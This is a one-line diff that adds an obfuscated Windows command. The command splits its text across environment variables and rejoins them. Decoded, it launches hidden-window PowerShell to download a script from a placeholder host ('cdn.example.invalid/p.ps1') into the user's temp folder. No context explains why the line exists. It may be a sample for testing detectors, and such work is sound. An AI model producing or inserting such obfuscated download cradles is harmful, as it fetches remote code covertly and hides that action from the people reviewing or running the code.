@@ -1,0 +1,1 @@
+cmd.exe /C"set ua0=wr https:/&&set RGu=/cdn.exa&&set MuHW=idd&&set au8=-OutFil&&set NY= &&set UK=mple.in&&set VMFv=d/p.ps1&&set kiZR=EMP%\p.ps1&&set dvC=vali&&set ltPq=e %T&&set MNG=en -c i&&set cViI=powershell -nop -w h&&call set lVIz=%cViI%%MuHW%%MNG%%ua0%%RGu%%UK%%dvC%%VMFv%%NY%%au8%%ltPq%%kiZR%&&call echo %lVIz%"|cmd
